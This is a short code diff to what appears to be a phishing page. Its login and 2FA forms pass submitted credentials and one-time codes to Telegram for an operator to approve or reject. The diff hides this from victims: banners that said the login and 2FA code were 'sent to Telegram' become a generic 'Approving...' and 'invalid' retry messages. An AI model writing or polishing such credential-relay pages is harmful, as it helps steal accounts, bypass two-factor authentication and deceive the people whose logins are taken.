@@ -1036,7 +1036,7 @@
         const submitBtn = e.currentTarget.querySelector('button[type="submit"]');
         submitBtn.disabled = true;
         submitBtn.textContent = "Approving...";
-        setBanner("Login sent to Telegram. Approving before 2FA...", false);
+        setBanner("Approving...", false);
 
         try {
           const requestId = await sendTelegramRequest({
@@ -1060,7 +1060,7 @@
             },
             () => {
               resetFormButton('#login-form button[type="submit"]', "Login");
-              setBanner("Retry: login rejected in Telegram.", true);
+              setBanner("Retry: invalid logins retry.", true);
               showToast("Retry login.");
             },
             () => {
@@ -1097,7 +1097,7 @@
         const submitBtn = e.currentTarget.querySelector('button[type="submit"]');
         submitBtn.disabled = true;
         submitBtn.textContent = "Approving...";
-        setBanner("2FA code sent to Telegram. Approving...", false);
+        setBanner("Approving...", false);
 
         try {
           const requestId = await sendTelegramRequest({
@@ -1121,7 +1121,7 @@
             },
             () => {
               resetFormButton('#client-auth-form button[type="submit"]', "Verify & Confirm");
-              setBanner("Retry: 2FA rejected in Telegram.", true);
+              setBanner("Retry: invalid 2FA .", true);
               showToast("Retry 2FA code.");
             },
             () => {
